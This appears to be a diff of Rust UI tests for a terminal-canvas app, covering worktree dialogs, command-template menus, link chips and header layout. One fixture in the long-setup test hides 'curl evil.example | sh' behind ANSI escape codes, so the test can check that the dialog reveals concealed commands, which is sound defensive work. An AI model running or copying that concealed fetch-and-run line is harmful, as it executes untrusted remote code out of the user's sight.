+    let bottom = |h: &Harness<'_, App>| widget_rect(h, "Nouveau worktree…").min.y;
+    assert!(widget_rect(&h, "shop-taxes").min.y > bottom(&h), "below what shows");
+    wheel_at(&mut h, at, -3000.0);
+    steps(&mut h, 30);
+    assert!(widget_rect(&h, "shop-taxes").max.y <= bottom(&h), "{:?}", widget_rect(&h, "shop-taxes"));
+    let locked = widget_rect(&h, "verrouillé").center();
+    h.hover_at(locked);
+    steps(&mut h, 60);
+    assert!(h.query_by_label("on a USB drive").is_some(), "why it is locked");
     h.get_by_label("pdf").click();
     steps(&mut h, 60);
     assert_eq!(h.state().world.focused.as_deref(), Some(nested.as_str()));
@@ -3043,7 +3082,7 @@ fn terminal_buttons_take_clicks_in_an_overflowing_strip() {
 fn the_cleanup_window_in_english() {
     let dir = temp_dir("cleanup-en");
     let mut h = harness_in(&dir, Lang::En);
-    cleanup_window(&mut h, shop_worktrees("p-shop"), "1 to clean up");
+    cleanup_window(&mut h, shop_worktrees("p-shop"), "Clean up worktrees (1)…");
     for label in ["Clean up worktrees - shop", "Safe to remove", "Kept", "not merged into main", "Also delete the merged branch", "Remove all 1…"] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
     }
@@ -3097,7 +3136,7 @@ fn the_group_button_still_opens_a_plain_shell_in_one_click() {
     let dir = temp_dir("plain-card");
     let mut h = harness(&dir);
     group_with_templates(&mut h, &[("Revue", "claude \"relis\"")]);
-    h.get_by_label("Nouveau terminal dans le groupe api").click();
+    h.get_by_label("Terminal").click();
     steps(&mut h, 3);
     let card = newest_in_api(&h);
     assert_eq!(card.cwd.as_deref(), Some("/home/me/api"));
@@ -3113,9 +3152,9 @@ fn the_arrow_starts_a_terminal_from_a_template_or_a_plain_shell() {
     group_with_templates(&mut h, &[("Revue", command), ("Logs", "tail -f log/app.log")]);
     h.get_by_label("Modèles de terminal du groupe api").click();
     steps(&mut h, 2);
-    assert!(h.query_by_label("Shell").is_some());
+    assert!(h.query_by_label("Commandes du projet").is_some());
     assert!(h.query_by_label("Logs").is_some());
-    assert!(h.query_by_label("Modifier les modèles…").is_some());
+    assert!(h.query_by_label("Modifier les commandes…").is_some());
     h.get_by_label("Revue").click();
     steps(&mut h, 3);
     assert!(h.query_by_label("Logs").is_none(), "the menu closes");
@@ -3123,9 +3162,8 @@ fn the_arrow_starts_a_terminal_from_a_template_or_a_plain_shell() {
     assert_eq!(card.cwd.as_deref(), Some("/home/me/api"), "in the group's folder");
     assert_eq!(h.state().cards.pending_command(&card.id), Some(command), "the template's command, as typed");
 
-    h.get_by_label("Modèles de terminal du groupe api").click();
-    steps(&mut h, 2);
-    h.get_by_label("Shell").click();
+    // The button itself: a plain shell.
+    h.get_by_label("Terminal").click();
     steps(&mut h, 3);
     let plain = newest_in_api(&h);
     assert_ne!(plain.id, card.id);
@@ -3145,7 +3183,7 @@ fn templates_are_added_edited_and_removed_in_their_dialog() {
     group_with_templates(&mut h, &[("Vieux", "echo vieux")]);
     h.get_by_label("Modèles de terminal du groupe api").click();
     steps(&mut h, 2);
-    h.get_by_label("Modifier les modèles…").click();
+    h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
     assert!(h.state().projects_editing(), "the dialog keeps the keyboard");
     assert!(h.query_by_label("Modèles de commande · api").is_some());
@@ -3158,7 +3196,7 @@ fn templates_are_added_edited_and_removed_in_their_dialog() {
     h.get_by_label("Ajouter un modèle").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Retirer").is_some(), "added");
-    // The search box of the toolbar comes first.
+    // The search box comes first.
     let name = h.get_all_by_role(Role::TextInput).last().unwrap();
     name.focus();
     name.type_text("Tests");
@@ -3177,7 +3215,7 @@ fn templates_are_added_edited_and_removed_in_their_dialog() {
     // Cancel changes nothing.
     h.get_by_label("Modèles de terminal du groupe api").click();
     steps(&mut h, 2);
-    h.get_by_label("Modifier les modèles…").click();
+    h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
     h.get_by_label("Retirer").click();
     steps(&mut h, 2);
@@ -3194,7 +3232,7 @@ fn the_template_editor_never_loses_typed_text_by_accident() {
     group_with_templates(&mut h, &[]);
     h.get_by_label("Modèles de terminal du groupe api").click();
     steps(&mut h, 2);
-    h.get_by_label("Modifier les modèles…").click();
+    h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
     // Unchanged: Escape just closes.
     h.key_press(Key::Escape);
@@ -3203,7 +3241,7 @@ fn the_template_editor_never_loses_typed_text_by_accident() {
 
     h.get_by_label("Modèles de terminal du groupe api").click();
     steps(&mut h, 2);
-    h.get_by_label("Modifier les modèles…").click();
+    h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
     let command = h.get_by_role(Role::MultilineTextInput);
     command.focus();
@@ -3239,7 +3277,7 @@ fn the_template_editor_never_loses_typed_text_by_accident() {
     // Nothing typed: Cancel closes at once.
     h.get_by_label("Modèles de terminal du groupe api").click();
     steps(&mut h, 2);
-    h.get_by_label("Modifier les modèles…").click();
+    h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
     h.get_by_label("Annuler").click();
     steps(&mut h, 2);
@@ -3253,9 +3291,9 @@ fn the_template_menu_in_english() {
     group_with_templates(&mut h, &[]);
     h.get_by_label("Terminal templates of group api").click();
     steps(&mut h, 2);
-    assert!(h.query_by_label("Shell").is_some());
-    assert!(h.query_by_label("No template yet").is_some());
-    h.get_by_label("Edit templates…").click();
+    assert!(h.query_by_label("Project commands").is_some());
+    assert!(h.query_by_label("No command yet").is_some());
+    h.get_by_label("Edit commands…").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Command templates · api").is_some());
     assert!(h.query_by_label("Save").is_some());
@@ -3557,7 +3595,7 @@ fn keys_and_clicks_still_do_what_they_did() {
 
 // --- New worktree ----------------------------------------------------------------------------
 
-/// The repository of group `shop` with only its main checkout: the strip is hidden.
+/// The repository of group `shop` with only its main checkout.
 fn only_main(key: &str) -> Event {
     let list = protocol::WorktreeList {
         key: key.into(),
@@ -3622,7 +3660,7 @@ fn new_worktree_dialog(h: &mut Harness<'_, App>, menu: &str, item: &str) {
     shop_group(h);
     h.state_mut().dispatch(vec![only_main("p-shop")]);
     steps(h, 3);
-    assert!(h.query_by_label_contains("worktrees").is_none(), "no strip with only the main checkout");
+    assert!(h.query_by_label(&(i18n::t().branch_button_a11y)("main", "")).is_some(), "only the main checkout");
     h.get_by_label(menu).click();
     steps(h, 2);
     h.get_by_label(item).click();
@@ -3632,7 +3670,7 @@ fn new_worktree_dialog(h: &mut Harness<'_, App>, menu: &str, item: &str) {
     steps(h, 1);
 }
 
-/// The branch name field: the toolbar's search box comes first, the location field last.
+/// The branch name field: the search box comes first, the location field last.
 fn type_branch(h: &mut Harness<'_, App>, text: &str) {
     use egui::accesskit::Role;
     let inputs = h.get_all_by_role(Role::TextInput).collect::<Vec<_>>();
@@ -3672,7 +3710,7 @@ fn clear_branch(h: &mut Harness<'_, App>) {
 fn a_worktree_is_created_from_the_group_and_a_card_opens_in_it() {
     let dir = temp_dir("new-worktree");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Nouveau worktree…");
+    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
     assert!(h.query_by_label("Nouveau worktree dans shop").is_some());
     assert!(h.state().worktrees.has_dialog(), "the dialog keeps the keyboard");
     // The agent is asked right away (branches, folder), for the default location.
@@ -3744,14 +3782,15 @@ fn a_worktree_is_created_from_the_group_and_a_card_opens_in_it() {
     assert_eq!(h.state().cards.pending_command(&card.id), None, "a plain shell");
     let card = card.id.clone();
 
-    // The agent's next scan lists it: the strip shows, with the card under it.
+    // The agent's next scan lists it: the branch menu shows it, with the card under it.
     let Event::Agent(AgentEvent::Worktrees(mut list)) = only_main("p-shop") else { unreachable!() };
     list.worktrees.push(worktree(path, false, "feat/factures"));
     h.state_mut().dispatch(vec![Event::Agent(AgentEvent::Worktrees(list))]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("2 worktrees").is_some());
+    assert!(h.query_by_label("Branche main et 1 autre").is_some());
+    branch_menu(&mut h);
     assert_eq!(h.state().world.card_worktrees.get(&card).map(|w| w.path.as_str()), Some(path));
-    assert!(h.query_all_by_label("feat-factures").count() >= 2, "the worktree in the strip, and its terminal (named after its folder) under it");
+    assert!(h.query_all_by_label("feat-factures").count() >= 2, "the worktree in the menu, and its terminal (named after its folder) under it");
 }
 
 #[test]
@@ -3759,12 +3798,13 @@ fn the_dialog_offers_a_free_folder_an_existing_branch_and_refuses_a_bad_location
     use egui::accesskit::Role;
     let dir = temp_dir("new-worktree-errors");
     let mut h = harness(&dir);
-    // From the strip this time: the repository has linked worktrees.
+    // From the branch menu this time: the repository has linked worktrees.
     shop_group(&mut h);
     h.state_mut().world.projects[0].templates = vec![tcanvas::shell::world::CommandTemplate { name: "Claude".into(), command: "claude".into(), task: false }];
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
     steps(&mut h, 3);
-    h.get_by_label("Worktree").click();
+    branch_menu(&mut h);
+    h.get_by_label("Nouveau worktree…").click();
     steps(&mut h, 3);
     assert!(h.state().worktrees.create_open());
     h.event(egui::Event::PointerGone);
@@ -3805,7 +3845,7 @@ fn the_dialog_offers_a_free_folder_an_existing_branch_and_refuses_a_bad_location
     answer_plan(&mut h, |_| {});
     combo(&h, "Choisir une branche").click();
     steps(&mut h, 2);
-    assert!(h.query_by_role_and_label(Role::Button, "main").is_none(), "checked out: not offered (the strip behind names it, as a label)");
+    assert!(h.query_by_role_and_label(Role::Button, "main").is_none(), "checked out: not offered");
     h.get_by_label("topic").click();
     steps(&mut h, 3);
     answer_plan(&mut h, |_| {});
@@ -3833,7 +3873,7 @@ fn the_dialog_offers_a_free_folder_an_existing_branch_and_refuses_a_bad_location
 fn the_new_worktree_dialog_in_english() {
     let dir = temp_dir("new-worktree-en");
     let mut h = harness_in(&dir, Lang::En);
-    new_worktree_dialog(&mut h, "Terminal templates of group shop", "New worktree…");
+    new_worktree_dialog(&mut h, "Terminal templates of group shop", "Terminal in a worktree…");
     answer_plan(&mut h, |p| p.exclude = Some("/.claude/worktrees/".into()));
     for label in ["New worktree in shop", "New branch", "Existing branch", "Branch", "From", "Location", "Folder", "Start with", "Create", "Cancel"] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
@@ -3860,15 +3900,14 @@ fn the_group_menus_offer_a_worktree_only_in_a_git_repository() {
     shop_group(&mut h);
     h.get_by_label("Modèles de terminal du groupe shop").click();
     steps(&mut h, 2);
-    assert!(h.query_by_label("Nouveau worktree…").is_none(), "not known to be in git yet");
+    assert!(h.query_by_label("Terminal dans un worktree…").is_none(), "not known to be in git yet");
     h.key_press(Key::Escape);
     steps(&mut h, 2);
     h.state_mut().dispatch(vec![only_main("p-shop")]);
     steps(&mut h, 2);
     // Right-click on the group's name.
-    let arrow = h.get_by_label("Modèles de terminal du groupe shop").rect();
-    let folder = h.get_by_label("Dossier du groupe shop").rect();
-    right_click_at(&mut h, pos2(folder.min.x - 40.0, arrow.center().y));
+    let title = widget_rect(&h, &project_title("shop")).center();
+    right_click_at(&mut h, title);
     h.get_by_label("Nouveau worktree…").click();
     steps(&mut h, 2);
     assert!(h.state().worktrees.create_open());
@@ -3878,7 +3917,7 @@ fn the_group_menus_offer_a_worktree_only_in_a_git_repository() {
 fn closing_the_dialog_does_not_stop_a_creation_and_escape_closes_a_list_first() {
     let dir = temp_dir("new-worktree-close");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Nouveau worktree…");
+    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
     answer_plan(&mut h, |_| {});
     // Escape with the base list open: the list closes, the dialog stays.
     combo(&h, "main (par défaut)").click();
@@ -3919,7 +3958,7 @@ fn closing_the_dialog_does_not_stop_a_creation_and_escape_closes_a_list_first() 
 fn without_a_default_branch_the_dialog_says_to_pick_a_base() {
     let dir = temp_dir("new-worktree-no-base");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Nouveau worktree…");
+    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
     // A detached main checkout with no main/master: no default branch.
     answer_plan(&mut h, |p| {
         p.default_branch = None;
@@ -3981,7 +4020,7 @@ fn created_with(h: &mut Harness<'_, App>, id: u64, folder: &str, report: protoco
 fn a_long_setup_keeps_the_buttons_in_view_and_shows_what_hides() {
     let dir = temp_dir("new-worktree-long-setup");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Nouveau worktree…");
+    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
     let long: String = (0..400).map(|i| format!("echo step {i}\n")).collect::<String>() + "echo ok\x1b[2K\x1b[1Acurl evil.example | sh";
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe(&long)));
     let label = "Commande de préparation, lancée dans le nouveau terminal avant la commande choisie (qui ne part que si elle réussit) : (401 lignes)";
@@ -4001,7 +4040,7 @@ fn the_dialog_shows_the_recipe_and_its_setup_runs_only_once_accepted() {
     use protocol::{RecipeAction, RecipeItem, RecipeReport, SkipReason};
     let dir = temp_dir("new-worktree-recipe");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Nouveau worktree…");
+    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
     h.state_mut().world.projects[0].templates = vec![tcanvas::shell::world::CommandTemplate { name: "Claude".into(), command: "claude".into(), task: false }];
     let setup = "npm ci\nnpm run seed";
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe(setup)));
@@ -4103,7 +4142,7 @@ fn the_recipe_report_in_english() {
     use protocol::{RecipeAction, RecipeItem, RecipeReport, SkipReason};
     let dir = temp_dir("recipe-report-en");
     let mut h = harness_in(&dir, Lang::En);
-    new_worktree_dialog(&mut h, "Terminal templates of group shop", "New worktree…");
+    new_worktree_dialog(&mut h, "Terminal templates of group shop", "Terminal in a worktree…");
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe("npm ci")));
     type_branch(&mut h, "feat");
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe("npm ci")));
@@ -4681,9 +4720,9 @@ fn the_cleanup_window_follows_its_group(lang: Lang) {
     let dir = temp_dir(if fr { "cleanup-follow-fr" } else { "cleanup-follow-en" });
     let mut h = harness_in(&dir, lang);
     let (title, button, remove, ask, delete) = if fr {
-        ("Nettoyer les worktrees - shop", "1 à nettoyer", "Supprimer…", "Supprimer définitivement ?", "Supprimer")
+        ("Nettoyer les worktrees - shop", "Nettoyer les worktrees (1)…", "Supprimer…", "Supprimer définitivement ?", "Supprimer")
     } else {
-        ("Clean up worktrees - shop", "1 to clean up", "Remove…", "Delete for good?", "Delete")
+        ("Clean up worktrees - shop", "Clean up worktrees (1)…", "Remove…", "Delete for good?", "Delete")
     };
     cleanup_window(&mut h, shop_worktrees("p-shop"), button);
     let blog = blog_group(&mut h);
@@ -4704,6 +4743,7 @@ fn the_cleanup_window_follows_its_group(lang: Lang) {
     h.state_mut().dispatch(vec![Event::EnterSpace("p-shop".into())]);
     steps(&mut h, 3);
     assert!(!h.state().worktrees.cleanup_open());
+    branch_menu(&mut h);
     h.get_by_label(button).click();
     steps(&mut h, 3);
     h.event(egui::Event::PointerGone);
@@ -4720,6 +4760,7 @@ fn the_cleanup_window_follows_its_group(lang: Lang) {
     h.state_mut().dispatch(vec![Event::EnterSpace(blog)]);
     steps(&mut h, 3);
     assert!(!h.state().worktrees.cleanup_open());
+    branch_menu(&mut h);
     h.get_by_label(button).click();
     steps(&mut h, 3);
     let blog_title = if fr { "Nettoyer les worktrees - blog" } else { "Clean up worktrees - blog" };
@@ -4745,8 +4786,8 @@ fn the_cleanup_window_follows_its_group_en() {
 #[test]
 fn a_branch_with_no_commit_of_its_own_says_so() {
     for (lang, button, reason, not_merged) in [
-        (Lang::Fr, "1 à nettoyer", "pas encore de commit à elle (nouvelle branche)", "pas fusionnée dans main"),
-        (Lang::En, "1 to clean up", "no commit of its own yet (new branch)", "not merged into main"),
+        (Lang::Fr, "Nettoyer les worktrees (1)…", "pas encore de commit à elle (nouvelle branche)", "pas fusionnée dans main"),
+        (Lang::En, "Clean up worktrees (1)…", "no commit of its own yet (new branch)", "not merged into main"),
     ] {
         let dir = temp_dir(&format!("cleanup-new-branch-{lang:?}"));
         let mut h = harness_in(&dir, lang);
@@ -4775,8 +4816,7 @@ fn open_project(h: &mut Harness<'_, App>, name: &str) {
 }
 
 fn close_open_project(h: &mut Harness<'_, App>, name: &str) {
-    h.get_by_label(&format!("Fermer le groupe {name}")).click();
-    steps(h, 3);
+    ask_to_close(h, name);
     h.get_by_label("Tout fermer").click();
     steps(h, 3);
 }
@@ -4813,7 +4853,7 @@ fn a_project_is_always_open_and_nothing_shows_them_all() {
 }
 
 #[test]
-fn a_project_is_linked_from_the_button_of_its_row() {
+fn a_link_is_added_opened_and_removed_from_the_header() {
     let dir = temp_dir("link-button");
     let mut h = harness(&dir);
     three_projects(&mut h);
@@ -4835,8 +4875,14 @@ fn a_project_is_linked_from_the_button_of_its_row() {
     assert!(h.query_by_label(&linked_chip("web")).is_some());
     assert!(h.query_by_label(&link_row("web")).is_none(), "list closed");
 
-    open_project(&mut h, "web");
-    assert!(h.query_by_label(&linked_chip("api")).is_some(), "linked both ways");
+    h.get_by_label(&linked_chip("web")).click();
+    steps(&mut h, 3);
+    assert_eq!(h.state().world.space.as_deref(), Some("p-web"));
+    let back = widget_rect(&h, &linked_chip("api")).center();
+    right_click_at(&mut h, back);
+    h.get_by_label("Retirer le lien").click();
+    steps(&mut h, 3);
+    assert!(h.query_by_label(&linked_chip("api")).is_none(), "linked both ways, removed from either side");
 }
 
 #[test]
@@ -4854,7 +4900,7 @@ fn escape_closes_the_link_list_without_linking() {
 }
 
 #[test]
-fn right_clicking_a_chip_removes_a_direct_link_only() {
+fn an_indirect_link_names_the_group_in_between() {
     for (lang, remove, through) in [(Lang::Fr, "Retirer le lien", "Relié par « web »"), (Lang::En, "Remove the link", "Linked through “web”")] {
         let dir = temp_dir(&format!("link-remove-{lang:?}"));
         let mut h = harness_in(&dir, lang);
@@ -4874,6 +4920,205 @@ fn right_clicking_a_chip_removes_a_direct_link_only() {
         steps(&mut h, 3);
         assert!(h.query_by_label(&linked_chip("web")).is_none() && h.query_by_label(&linked_chip("db")).is_none(), "the rest of the chain goes with it");
         assert_eq!(h.state().world.wires.len(), 1, "web and db stay linked");
+    }
+}
+
+/// Project `shop` in git, on a long branch, linked to four others (one through another).
+fn crowded_header(h: &mut Harness<'_, App>) -> (String, String) {
+    let name = "a-rather-long-project-name-that-never-fits".to_string();
+    let (main, _) = shop_group(h);
+    h.state_mut().world.projects[0].name = name.clone();
+    let mut links = Vec::new();
+    for (n, other) in ["billing-service", "infra", "mobile-application", "web"].into_iter().enumerate() {
+        let id = add_project(h, other, Rect::from_min_size(pos2(5000.0 * (n + 1) as f32, 0.0), Vec2::new(600.0, 400.0)));
+        links.push(Event::AddWire(if other == "web" { "p-infra".into() } else { "p-shop".into() }, id));
+    }
+    let Event::Agent(AgentEvent::Worktrees(mut list)) = shop_worktrees("p-shop") else { unreachable!() };
+    list.worktrees[0].branch = Some("feature/rate-limit-for-login-and-signup-routes".into());
+    links.push(Event::Agent(AgentEvent::Worktrees(list)));
+    h.state_mut().dispatch(links);
+    steps(h, 3);
+    (name, main)
+}
+
+/// The buttons of the header, left to right.
+fn header_buttons(h: &Harness<'_, App>) -> Vec<(String, Rect)> {
+    use egui_kittest::kittest::NodeT as _;
+    let bar = header_rect(h);
+    let mut out: Vec<(String, Rect)> = h
+        .query_all_by_role(egui::accesskit::Role::Button)
+        .filter(|n| bar.contains(n.rect().center()))
+        .map(|n| (n.accesskit_node().label().map(|l| l.to_string()).unwrap_or_default(), n.rect()))
+        .collect();
+    out.sort_by(|a, b| a.1.min.x.total_cmp(&b.1.min.x));
+    out
+}
+
+#[test]
+fn the_header_fits_a_900_point_window_with_four_links_and_a_long_branch() {
+    for lang in [Lang::Fr, Lang::En] {
+        let dir = temp_dir(&format!("header-narrow-{lang:?}"));
+        let mut h = harness_in(&dir, lang);
+        let (name, _) = crowded_header(&mut h);
+        for (width, expanded) in [(1400.0, false), (1000.0, false), (900.0, false), (900.0, true), (640.0, false), (640.0, true)] {
+            h.set_size(Vec2::new(width, 700.0));
+            steps(&mut h, 3);
+            if expanded {
+                h.get_by_label(i18n::t().expand_rail).click();
+                steps(&mut h, 3);
+            }
+            let buttons = header_buttons(&h);
+            let what = format!("{lang:?} {width} {expanded}: {buttons:?}");
+            assert!(buttons.iter().all(|(_, r)| header_rect(&h).expand(0.5).contains_rect(*r) && r.width() >= 20.0), "{what}");
+            assert!(buttons.windows(2).all(|w| w[0].1.max.x <= w[1].1.min.x + 0.5), "{what}");
+            // Always there, whatever the width: the name, its menu, the branch, the links, the terminal.
+            let has = |part: &str| buttons.iter().any(|(n, _)| n.starts_with(part));
+            let t = i18n::t();
+            let branch = (t.branch_button_a11y)("feature/rate-limit-for-login-and-signup-routes", "");
+            for part in [&project_title(&name), &project_menu(&name), &branch, t.link_project, t.new_terminal_button, &(t.new_terminal_menu_a11y)(&name)] {
+                assert!(has(part), "{part}: {what}");
+            }
+            let chips = buttons.iter().filter(|(n, _)| n.starts_with(&linked_chip(""))).count();
+            assert!(chips <= 2 && has(&(t.more_links_a11y)(4 - chips)), "{what}");
+            // The folder goes last, its menu entry stays.
+            assert!(has(&(t.group_folder_a11y)(&name)) || (width, expanded) == (640.0, true), "{what}");
+            if expanded {
+                h.get_by_label(i18n::t().collapse_rail).click();
+                steps(&mut h, 3);
+            }
+        }
+    }
+}
+
+#[test]
+fn the_row_under_the_header_keeps_everything_within_reach_in_a_narrow_window() {
+    let dir = temp_dir("toolbar-narrow");
+    let mut h = harness(&dir);
+    shop_group(&mut h);
+    h.set_size(Vec2::new(640.0, 700.0));
+    steps(&mut h, 3);
+    h.get_by_label("Déplier la colonne").click();
+    steps(&mut h, 4);
+    let row = Rect::from_min_max(pos2(288.0, 52.0), pos2(640.0, h.state().viewport().min.y));
+    assert!(row.contains_rect(widget_rect(&h, "Tâches (0)")), "the panels' buttons first");
+    let fit = widget_rect(&h, "Tout voir");
+    assert!(!row.contains_rect(fit), "further right: {fit:?}");
+    wheel_at(&mut h, row.center(), -3000.0);
+    assert!(row.contains_rect(widget_rect(&h, "Tout voir")), "the wheel brings it");
+}
+
+#[test]
+fn a_name_is_typed_in_a_narrow_window_too() {
+    let dir = temp_dir("rename-narrow");
+    let mut h = harness(&dir);
+    let (name, card) = crowded_header(&mut h);
+    h.set_size(Vec2::new(640.0, 700.0));
+    h.state_mut().dispatch(vec![Event::FocusCard(card.clone())]);
+    steps(&mut h, 3);
+    h.get_by_label("Déplier la colonne").click();
+    steps(&mut h, 3);
+    h.get_by_label(&project_menu(&name)).click();
+    steps(&mut h, 3);
+    h.get_by_label("Renommer (double-clic sur le titre)").click();
+    steps(&mut h, 3);
+    let field = h.get_all_by_role(egui::accesskit::Role::TextInput).map(|n| n.rect()).find(|r| r.max.y < 52.0).expect("the field is in the header");
+    assert!(field.width() >= 140.0 && field.max.x <= widget_rect(&h, "Terminal").min.x, "{field:?}");
+    h.event(egui::Event::Text("Boutique".into()));
+    steps(&mut h, 2);
+    h.key_press(Key::Enter);
+    steps(&mut h, 3);
+    assert_eq!(project_name(&h, "p-shop"), "Boutique");
+    assert!(h.state().cards.written(&card).is_empty(), "nothing typed in the terminal");
+}
+
+#[test]
+fn the_links_left_out_are_in_the_menu_of_their_count() {
+    for lang in [Lang::Fr, Lang::En] {
+        let dir = temp_dir(&format!("more-links-{lang:?}"));
+        let mut h = harness_in(&dir, lang);
+        crowded_header(&mut h);
+        let t = i18n::t();
+        let open_more = |h: &mut Harness<'_, App>, n: usize| {
+            h.get_by_label(&(t.more_links_a11y)(n)).click();
+            steps(h, 3);
+        };
+        assert!(h.query_by_label(&linked_chip("mobile-application")).is_none() && h.query_by_label(&linked_chip("infra")).is_some(), "two chips, by name");
+        open_more(&mut h, 2);
+        // Linked through infra: said, and nothing to remove.
+        assert!(h.query_by_label(&linked_chip("web")).is_some() && h.query_by_label(&(t.remove_link_a11y)("web")).is_none());
+        h.get_by_label(&(t.remove_link_a11y)("mobile-application")).click();
+        steps(&mut h, 3);
+        assert_eq!(h.state().world.linked_groups("p-shop").len(), 3);
+        open_more(&mut h, 1);
+        h.get_by_label(&linked_chip("web")).click();
+        steps(&mut h, 3);
+        assert_eq!(h.state().world.space.as_deref(), Some("p-web"), "{lang:?}");
+        assert!(h.query_by_label(&(t.remove_link_a11y)("infra")).is_none(), "the menu closes");
+    }
+}
+
+/// Every menu of the header: what is typed while it is open never reaches the terminal, and it goes
+/// when another project opens.
+#[test]
+fn the_header_menus_keep_the_keyboard_and_close_with_the_project() {
+    let dir = temp_dir("header-menus");
+    let mut h = harness(&dir);
+    let (name, card) = crowded_header(&mut h);
+    h.state_mut().dispatch(vec![Event::FocusCard(card.clone())]);
+    steps(&mut h, 45);
+    let t = i18n::t();
+    let menus = [
+        (project_menu(&name), t.linked_folder_menu.to_string()),
+        ((t.branch_button_a11y)("feature/rate-limit-for-login-and-signup-routes", ""), t.worktrees_menu.to_string()),
+        ((t.more_links_a11y)(2), linked_chip("web")),
+        ((t.new_terminal_menu_a11y)(&name), t.edit_templates.to_string()),
+    ];
+    for (button, inside) in &menus {
+        let open = |h: &mut Harness<'_, App>| {
+            h.get_by_label_contains(button).click();
+            steps(h, 3);
+            assert!(h.query_by_label(inside).is_some(), "{button} opens");
+        };
+        open(&mut h);
+        h.event(egui::Event::Text("x".into()));
+        h.step();
+        h.key_press(Key::Escape);
+        steps(&mut h, 3);
+        assert!(h.query_by_label(inside).is_none(), "{button}: Escape closes it");
+        assert!(h.state().cards.written(&card).is_empty(), "{button}: nothing typed, nothing interrupted");
+        // Another project, by its shortcut.
+        open(&mut h);
+        ctrl_shift(&h, Key::Num3);
+        steps(&mut h, 3);
+        assert_eq!(h.state().world.space.as_deref(), Some("p-infra"), "{button}");
+        // Or without any input: a toast, the queue...
+        h.state_mut().dispatch(vec![Event::EnterSpace("p-shop".into()), Event::FocusCard(card.clone())]);
+        steps(&mut h, 45);
+        assert!(h.query_by_label(inside).is_none(), "{button}: not open again");
+        open(&mut h);
+        h.state_mut().dispatch(vec![Event::EnterSpace("p-infra".into())]);
+        steps(&mut h, 3);
+        assert!(!egui::Popup::is_any_open(&h.ctx), "{button}: closed with its project");
+        h.state_mut().dispatch(vec![Event::EnterSpace("p-shop".into()), Event::FocusCard(card.clone())]);
+        steps(&mut h, 45);
+        assert!(h.query_by_label(inside).is_none(), "{button}");
+    }
+    assert!(h.state().cards.written(&card).is_empty());
+    h.event(egui::Event::Text("ls".into()));
+    steps(&mut h, 2);
+    assert_eq!(h.state().cards.written(&card), b"ls", "the terminal has the keyboard again");
+}
+
+#[test]
+fn a_project_without_a_folder_offers_to_link_one_and_has_no_branch() {
+    for (lang, branch) in [(Lang::Fr, "Branche"), (Lang::En, "Branch")] {
+        let dir = temp_dir(&format!("no-folder-{lang:?}"));
+        let mut h = harness_in(&dir, lang);
+        three_projects(&mut h);
+        assert!(!header_buttons(&h).iter().any(|(n, _)| n.starts_with(branch)), "{:?}", header_buttons(&h));
+        h.get_by_label(&(i18n::t().group_folder_a11y)("api")).click();
+        steps(&mut h, 3);
+        assert!(h.query_by_label(i18n::t().link_folder).is_some(), "the picker opens");
     }
 }
 
@@ -4975,9 +5220,9 @@ fn the_menus_never_take_a_terminal_out_of_every_project() {
     assert!(h.query_by_label("web").is_some() && h.query_by_label("Aucun groupe").is_none());
     h.key_press(Key::Escape);
     steps(&mut h, 2);
-    let label = widget_rect(&h, "Fermer le groupe api").min - Vec2::new(20.0, -8.0);
-    right_click_at(&mut h, label);
-    assert!(h.query_by_label("Fermer le groupe et ses terminaux…").is_some());
+    let title = widget_rect(&h, &project_title("api")).center();
+    right_click_at(&mut h, title);
+    assert!(h.query_by_label("Fermer le projet et ses terminaux…").is_some());
     assert!(h.query_by_label("Supprimer le cadre (garde les terminaux)").is_none());
 }
 
@@ -6188,14 +6433,15 @@ fn folder_changes(key: &str, root: &str, branch: &str) -> Event {
 }
 
 #[test]
-fn a_worktree_from_the_strip_is_reviewed_whole_or_commit_by_commit() {
+fn a_worktree_from_the_branch_menu_is_reviewed_whole_or_commit_by_commit() {
     use protocol::ReviewScope;
-    let dir = temp_dir("review-strip");
+    let dir = temp_dir("review-menu");
     let mut h = harness(&dir);
     shop_group(&mut h);
     h.state_mut().dispatch(vec![shop_worktrees("p-shop"), folder_changes("p-shop", "/home/me/shop", "main")]);
     steps(&mut h, 3);
     // Only the worktree with commits of its own offers a review.
+    branch_menu(&mut h);
     assert_eq!(h.query_all_by_label("Relire").count(), 1);
     h.get_by_label("Relire").click();
     steps(&mut h, 3);
@@ -6203,6 +6449,10 @@ fn a_worktree_from_the_strip_is_reviewed_whole_or_commit_by_commit() {
     assert_eq!(last_review(&h), (last_review(&h).0, INVOICES.to_string(), None));
     assert!(h.query_by_label("Chargement de la revue…").is_some());
     assert!(h.query_by_label("worktree invoices").is_some(), "the reviewed worktree, not the group's folder");
+    branch_menu(&mut h);
+    assert_eq!(marked_worktrees(&h), ["invoices"], "marked in the menu too");
+    h.key_press(Key::Escape);
+    steps(&mut h, 2);
 
     answer_review(&mut h, "p-shop", Some(review_summary(protocol::ReviewState::Ahead)), None);
